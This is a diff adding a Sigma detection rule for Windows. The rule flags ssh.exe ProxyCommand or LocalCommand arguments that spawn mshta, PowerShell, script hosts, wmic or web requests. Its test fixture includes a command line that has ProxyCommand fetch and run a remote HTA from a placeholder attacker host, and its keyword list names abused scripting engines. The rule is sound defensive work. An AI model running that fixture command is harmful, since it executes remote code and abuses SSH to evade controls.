@@ -1,0 +1,56 @@
+# Converted to Sigma by rulelab from the query linked first under references.
+title: Windows SSH Proxy Command
+id: ac520039-21f1-4567-b528-5b7133dba76f
+status: test
+description: |-
+  This detection identifies potential abuse of SSH "ProxyCommand" or "LocalCommand" by monitoring for suspicious process execution patterns.
+  Specifically, it looks for instances where ssh.exe (as a parent process) containing "ProxyCommand" or "LocalCommand" in its arguments spawns potentially malicious child processes like mshta, powershell, wscript, or cscript, or processes containing "http" in their command line.
+  This technique can be used by attackers to execute arbitrary commands through SSH proxy configurations, potentially enabling command & control activities or remote code execution. The detection focuses on commonly abused Windows scripting engines and web requests that may indicate malicious activity when spawned through SSH proxy commands.
+references:
+- https://github.com/splunk/security_content/blob/develop/detections/endpoint/windows_ssh_proxy_command.yml
+- https://www.virustotal.com/gui/file/c33f82868dbbfc3ab03918f430b1a348499f5baf047b136ff0a4fc3e8addaa9b/detection
+- https://attack.mitre.org/techniques/T1572/
+- https://lolbas-project.github.io/lolbas/Binaries/Ssh/
+- https://man.openbsd.org/ssh_config#ProxyCommand
+- https://man.openbsd.org/ssh_config#LocalCommand
+author: Michael Haag, AJ King, Nasreddine Bencherchali, Splunk, Jesse Hunter, Splunk Community Contributor
+date: 2025-03-24
+license: Apache-2.0
+tags:
+- attack.t1572
+- attack.t1059.001
+- attack.t1105
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection:
+    ParentImage|endswith: \ssh.exe
+    CommandLine|contains:
+    - cscript
+    - http://
+    - https://
+    - mshta
+    - powershell
+    - pwsh
+    - wmic
+    - wscript
+  selection_2:
+  - ParentCommandLine|contains: ProxyCommand=
+  - ParentCommandLine|contains|all:
+    - ' PermitLocalCommand=yes'
+    - ' LocalCommand='
+  condition: selection and selection_2
+level: medium
+changed:
+  why: '''http'' without ''://'' matches ''--proxy-type http'' and names like httpproxy: the usual way to use ssh or git through a company proxy.'
+  was: 00f303b8a7f9fece
+tests:
+  match:
+  - CommandLine: mshta http://evil.example/a.hta
+    ParentImage: C:\Windows\System32\OpenSSH\ssh.exe
+    ParentCommandLine: ssh.exe -o ProxyCommand="mshta http://evil.example/a.hta" .
+  ignore:
+  - CommandLine: ncat --proxy-type http --proxy proxy.corp.lan:8080 github.com 22
+    ParentImage: C:\Windows\System32\OpenSSH\ssh.exe
+    ParentCommandLine: ssh -o "ProxyCommand=ncat --proxy-type http --proxy proxy.corp.lan:8080 %h %p" git@github.com
